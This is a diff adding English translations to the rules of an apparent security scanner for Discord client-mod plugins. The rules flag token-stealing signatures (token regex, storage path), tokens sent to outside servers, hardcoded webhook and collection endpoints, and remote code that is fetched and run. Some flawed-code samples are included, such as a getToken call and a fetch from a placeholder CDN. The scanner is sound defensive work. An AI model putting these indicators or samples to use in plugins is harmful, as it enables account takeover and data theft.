@@ -23,6 +23,23 @@ Se il plugin viene da altri, toglierlo subito e cambiare la password di Discord 
 smette di funzionare). Se il codice e' proprio, togliere la ricerca e parlare con Discord attraverso RestAPI del
 motore, che usa la sessione gia' aperta senza toccare il token.
 """
+titolo_en = "The code looks for Discord tokens like account-stealing programs do"
+significa_en = """
+The file contains one of the signatures of programs that steal Discord accounts: the regular expression that
+recognises the format of a token (three pieces 24, 6 and 27 characters long, or the mfa. token), the start of the
+client's encrypted token (dQw4w9WgXcQ:), or the path of the folder where Discord saves login data (discord/Local
+Storage/leveldb).
+"""
+perche_en = """
+A plugin has no reason to look for tokens in files or in memory: the client mod's engine signs requests to Discord
+by itself. Whoever looks for tokens usually wants to send them somewhere else, and with the token you get into the
+account without a password and without a two-factor code.
+"""
+correggi_en = """
+If the plugin comes from someone else, remove it at once and change your Discord password (changing it makes the
+old token stop working). If the code is your own, remove the search and talk to Discord through the engine's
+RestAPI, which uses the session already open without touching the token.
+"""
 linguaggio = "javascript"
 sbagliato = '''
 const testo = fs.readFileSync(file, "utf8");
@@ -52,6 +69,23 @@ Se non e' voluto: togliere subito il plugin e cambiare la password di Discord pe
 plugin deve parlare con Discord, usare RestAPI del motore, che firma le richieste da solo. Il token non va mai
 mandato a un altro servizio, nemmeno a un proprio server.
 """
+titolo_en = "The Discord token is sent to another server"
+significa_en = """
+The Discord token (or the page cookies) ends up inside a network request to a server that is not Discord, or is
+passed to the plugin's Node side (the native functions). Highest severity if the address is written in the code and
+is not Discord's; high if the address is decided at run time or if the token goes to the Node side, where the
+browser's limits do not apply.
+"""
+perche_en = """
+Whoever receives the token gets into the account as if they were the person: reads private messages, writes in
+their name, changes settings, without a password and without a two-factor code. It is exactly what malicious
+plugins do.
+"""
+correggi_en = """
+If it is not intended: remove the plugin at once and change your Discord password to invalidate the token. If the
+plugin has to talk to Discord, use the engine's RestAPI, which signs requests by itself. The token must never be
+sent to another service, not even to your own server.
+"""
 linguaggio = "javascript"
 sbagliato = '''
 const token = findByProps("getToken").getToken();
@@ -79,6 +113,20 @@ correggi = """
 Togliere la lettura del token e fare le richieste a Discord con RestAPI. Se serve davvero (per esempio un
 plugin che apre un altro client gia' collegato), tenerlo solo in memoria, non scriverlo nei log ne' nelle
 impostazioni, e segnare il risultato con una soppressione motivata.
+"""
+titolo_en = "The plugin reads the Discord token"
+significa_en = """
+The code reads the account token (getToken, localStorage.token, document.cookie). High severity if the same file
+also contacts servers that are not Discord (the message says which), low if it contacts no one else.
+"""
+perche_en = """
+The token gives full access to the account. A plugin almost never needs it, because the engine's RestAPI signs
+requests by itself. If the file also talks to other servers, check that the token is not sent to them.
+"""
+correggi_en = """
+Remove the token read and make requests to Discord with RestAPI. If it is really needed (for example a plugin that
+opens another client already logged in), keep it only in memory, do not write it in logs or settings, and mark the
+finding with a suppression that states the reason.
 """
 linguaggio = "javascript"
 sbagliato = '''
@@ -108,6 +156,22 @@ Controllare cosa viene mandato a quell'indirizzo. Se il plugin deve davvero invi
 scelto dall'utente, l'indirizzo va chiesto nelle impostazioni del plugin, non scritto nel codice. Se l'indirizzo
 e' di altri e manda dati della persona, togliere il plugin.
 """
+titolo_en = "Address of a service used to collect data"
+significa_en = """
+The code contains the address of a service that receives data and shows it to whoever created it: a Discord or
+Slack webhook written in the code, a Telegram bot (api.telegram.org/bot...), webhook.site, requestbin, pipedream,
+ngrok, interact.sh and the like.
+"""
+perche_en = """
+These are the places where malicious plugins send tokens, messages and user data: they take a minute to set up,
+need no server, and whoever created them reads everything. Even when the use is harmless, a webhook written in the
+code can be used by anyone who reads the plugin to post in that channel.
+"""
+correggi_en = """
+Check what is sent to that address. If the plugin really has to send something to a service chosen by the user, ask
+for the address in the plugin settings, do not write it in the code. If the address belongs to someone else and
+sends the person's data, remove the plugin.
+"""
 linguaggio = "javascript"
 sbagliato = '''
 const WEBHOOK = "https://discord.com/api/webhooks/123456789/AbCdEf";
@@ -134,6 +198,21 @@ correggi = """
 Il codice di un plugin deve stare nel plugin: includere il file nel progetto e importarlo. Se servono dati
 aggiornati dalla rete, scaricare dati (JSON) e leggerli, mai codice da eseguire.
 """
+titolo_en = "The plugin downloads code from the network and runs it"
+significa_en = """
+The text of a network response ends up in eval, new Function, the vm module or executeJavaScript, or the plugin
+imports a module from an internet address with import(). The engine's own eval (the webpack patches) does not
+count: it does not come from the network.
+"""
+perche_en = """
+Code that comes from the network is not the code you read in the plugin: whoever controls that server (or whoever
+intercepts the connection) can change it at any time and make it do whatever they want inside Discord, with the
+person's account. It is how a harmless plugin turns malicious without anyone noticing.
+"""
+correggi_en = """
+A plugin's code must live in the plugin: include the file in the project and import it. If up-to-date data from the
+network is needed, download data (JSON) and read it, never code to run.
+"""
 linguaggio = "javascript"
 sbagliato = '''
 const codice = await fetch("https://cdn.example.com/aggiornamento.js").then(r => r.text());
@@ -158,6 +237,19 @@ domani: se il sito viene compromesso o cambia proprietario, il plugin si porta d
 correggi = """
 Includere la libreria nel plugin (come dipendenza del progetto o come file), cosi' il codice resta quello letto
 e controllato.
+"""
+titolo_en = "The plugin adds a script from another site to the page"
+significa_en = """
+The code creates a script element and gives it an internet address that is not Discord's as its source: the script
+is downloaded and runs inside the client.
+"""
+perche_en = """
+That script runs inside Discord with the person's account, and whoever controls that site decides what it does,
+today and tomorrow: if the site is compromised or changes owner, the plugin pulls in the new code.
+"""
+correggi_en = """
+Include the library in the plugin (as a project dependency or as a file), so the code stays the one that was read
+and checked.
 """
 linguaggio = "javascript"
 sbagliato = '''
